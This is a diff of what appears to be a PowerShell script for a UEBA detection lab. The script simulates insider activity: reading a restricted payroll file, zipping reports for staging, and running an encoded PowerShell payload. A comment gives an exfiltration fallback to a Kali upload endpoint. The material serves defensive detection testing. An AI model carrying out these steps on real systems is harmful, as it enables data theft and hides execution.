@@ -149,7 +149,7 @@ Get-Acl C:\UEBA-Lab\Restricted | Format-List
             $Body = @"
 try { Get-ChildItem 'C:\UEBA-Lab\Restricted' -ErrorAction Stop } catch {}
 Start-Sleep -Seconds 5
-try { Get-Content 'C:\UEBA-Lab\Restricted\payroll_master.csv' -ErrorAction Stop } catch {}
+try { Get-Content 'C:\UEBA-Lab\Restricted\payroll_records.csv' -ErrorAction Stop } catch {}
 Start-Sleep -Seconds 6
 tar.exe -a -cf '$StageZip' 'C:\UEBA-Lab\Shared\Reports'
 "@
@@ -221,6 +221,8 @@ findstr.exe VERIFIED 'C:\UEBA-Lab\Personal\$TargetUser\work_notes.txt' | Out-Nul
             if (-not $DryRun) {
                 $ScenDStarted = $true
             }
+            # Endpoint /sync menjaga Zero Textual Label Leakage; T1041 Windows disinkronkan via Tahap B (Opsi 3B) di config/ueba_rules.json.
+            # Alternatif sementara bila aturan belum diperbarui: kirim ke http://<IP_KALI>:8888/upload.
             $Body = @"
 powershell.exe -NoProfile -EncodedCommand $EncodedPayload
 Start-Sleep -Seconds 5
